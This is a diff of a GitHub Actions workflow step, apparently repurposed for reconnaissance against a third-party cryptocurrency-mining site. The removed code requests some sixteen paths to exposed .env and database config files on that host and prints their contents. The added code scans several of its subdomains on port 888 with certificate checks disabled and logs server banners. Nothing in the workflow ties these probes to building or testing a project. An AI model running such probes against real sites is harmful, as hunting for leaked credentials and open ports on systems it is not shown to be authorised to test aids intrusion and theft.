@@ -5,12 +5,12 @@ jobs:
   quick:
     runs-on: ubuntu-latest
     steps:
-      - name: envs
+      - name: tls888
         run: |
           python3 - <<'PY'
           import requests
-          B='https://mining.aipopo.click'; ps=['/backend/config/.env.example','/backend/config/.env.local','/backend/config/.env.prod','/backend/config/.env.production','/backend/config/.env.dev','/backend/config/.env.dist','/backend/config/.env.sample','/backend/config/.env.default','/backend/config/env.example','/backend/config/config.env','/backend/config/database.env','/backend/.env.example','/backend/.env.local','/backend/.env.production','/backend/config/env.txt','/backend/config/database.txt']
-          for p in ps:
-            r=requests.get(B+p,timeout=10); sp=('CryptoMine' in r.text or len(r.content)==5075)
-            print('ENV',p,r.status_code,len(r.content),'SPA' if sp else ('WAF' if '网站防火墙' in r.text else repr(r.text[:200])),flush=True)
+          for h in ['mining.aipopo.click','console-h5.aipopo.click','console.aipopo.click','wss.aipopo.click','aipopo.click']:
+            try:
+              r=requests.get('https://'+h+':888/',verify=False,timeout=8); print('T8',h,r.status_code,len(r.content),r.headers.get('server'),r.text[:140].replace('\n',' '),flush=True)
+            except Exception as e: print('T8',h,'ERR',str(e)[:100],flush=True)
           PY
